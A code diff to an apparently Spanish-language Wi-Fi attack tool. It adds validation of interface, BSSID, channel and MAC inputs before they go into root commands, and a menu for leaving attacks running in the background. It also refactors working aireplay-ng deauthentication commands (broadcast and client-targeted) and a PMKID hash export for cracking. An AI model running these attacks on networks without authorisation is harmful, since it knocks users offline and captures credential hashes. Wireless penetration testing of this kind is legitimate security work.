@@ -11,9 +11,44 @@ from utilitis.terminal import launchInTerminal
 from utilitis.showClients import selectClient
 from utilitis.common import (
     RED, GREEN, YELLOW, GRAY, RESET,
-    capturesPath, requireTools, setChannel,
+    capturesPath, requireTools, runCommand, setChannel, shQuote,
+    isValidBssid, isValidChannel, isValidIface, isValidMac,
 )
+from utilitis.jobs import registerJob
 from config.logEvent import logEvent
+
+
+def _offerJobControl(proc, title, jobType, command, target):
+    """Ofrece dejar un ataque corriendo en segundo plano o detenerlo ahora.
+
+    El ataque se lanza en una ventana externa que sobrevive al menu. Esta
+    funcion permite registrarlo como trabajo activo (para verlo y detenerlo
+    luego) o pararlo inmediatamente.
+
+    Args:
+        proc: Objeto devuelto por launchInTerminal (con terminate/wait y pidFile).
+        title: Titulo legible del ataque.
+        jobType: Tipo corto del ataque, por ejemplo "deauth-client".
+        command: Comando real en ejecucion.
+        target: Descripcion del objetivo (essid/bssid).
+    """
+    print(f"\n{GRAY}El ataque corre en una ventana externa.{RESET}")
+    print("1. Dejarlo en segundo plano (seguira corriendo)")
+    print("2. Detenerlo ahora")
+    choice = input("--> ").strip()
+
+    if choice == "2":
+        proc.terminate()
+        try:
+            proc.wait(timeout=3)
+        except Exception:
+            pass
+        print(f"{YELLOW}[*] Ataque detenido.{RESET}")
+        return
+
+    # Por defecto se deja corriendo y se registra para gestionarlo despues.
+    registerJob(title, jobType, command, proc.pidFile, target)
+    print(f"{GREEN}[+] Ataque en segundo plano. Gestionalo desde el menu de ataques activos.{RESET}")
 
 
 def _prepare(target):
@@ -27,6 +62,16 @@ def _prepare(target):
         return None
     bssid = target["bssid"]
     ch = target["ch"]
+    # Validamos antes de interpolar en el comando que se ejecuta como root.
+    if not isValidIface(iface):
+        print(f"{RED}[!] Nombre de interfaz no valido: {iface}{RESET}")
+        return None
+    if not isValidBssid(bssid):
+        print(f"{RED}[!] BSSID no valido: {bssid}{RESET}")
+        return None
+    if not isValidChannel(ch):
+        print(f"{RED}[!] Canal no valido: {ch}{RESET}")
+        return None
     setChannel(iface, ch)
     return iface, bssid, ch
 
@@ -52,14 +97,15 @@ def deauthNetwork(target):
     if count == "0":
         print(f"{GRAY}    Modo continuo: cierra la ventana o pulsa Ctrl+C para detener.{RESET}")
 
-    proc = launchInTerminal(
-        "Deauth broadcast",
-        f"aireplay-ng --deauth {count} -a {bssid} {iface}",
-        keepOpen=True,
-    )
+    command = f"aireplay-ng --deauth {count} -a {bssid} {iface}"
+    proc = launchInTerminal("Deauth broadcast", command, keepOpen=True)
     if not proc:
         return
     logEvent(f"Deauth broadcast contra {bssid} (count={count})")
+    _offerJobControl(
+        proc, "Deauth broadcast", "deauth-broadcast", command,
+        f"{target['essid']} [{bssid}]",
+    )
     input("\nENTER para volver al menu...")
 
 
@@ -76,20 +122,24 @@ def deauthClient(target):
     clientMac = selectClient(target)
     if not clientMac:
         return
+    if not isValidMac(clientMac):
+        print(f"{RED}[!] MAC de cliente no valida: {clientMac}{RESET}")
+        return
 
     # selectClient reinicia el canal via airodump; lo volvemos a fijar.
     setChannel(iface, ch)
     count = _askCount()
     print(f"\n{YELLOW}[*] Deauth a {clientMac} en {target['essid']} ({bssid}).{RESET}")
 
-    proc = launchInTerminal(
-        "Deauth cliente",
-        f"aireplay-ng --deauth {count} -a {bssid} -c {clientMac} {iface}",
-        keepOpen=True,
-    )
+    command = f"aireplay-ng --deauth {count} -a {bssid} -c {clientMac} {iface}"
+    proc = launchInTerminal("Deauth cliente", command, keepOpen=True)
     if not proc:
         return
     logEvent(f"Deauth dirigido a {clientMac} en {bssid} (count={count})")
+    _offerJobControl(
+        proc, "Deauth cliente", "deauth-client", command,
+        f"{clientMac} en {target['essid']} [{bssid}]",
+    )
     input("\nENTER para volver al menu...")
 
 
@@ -213,9 +263,9 @@ def capturePMKID(target):
     from shutil import which
     if which("hcxpcapngtool"):
         hashFile = outDir / f"pmkid_{safe}.22000"
-        subprocess.run(
+        runCommand(
             ["hcxpcapngtool", "-o", str(hashFile), str(pcap)],
-            capture_output=True, text=True,
+            timeout=120,
         )
         if hashFile.exists() and hashFile.stat().st_size > 0:
             print(f"{GREEN}[+] Hash PMKID/EAPOL exportado:{RESET} {hashFile}")
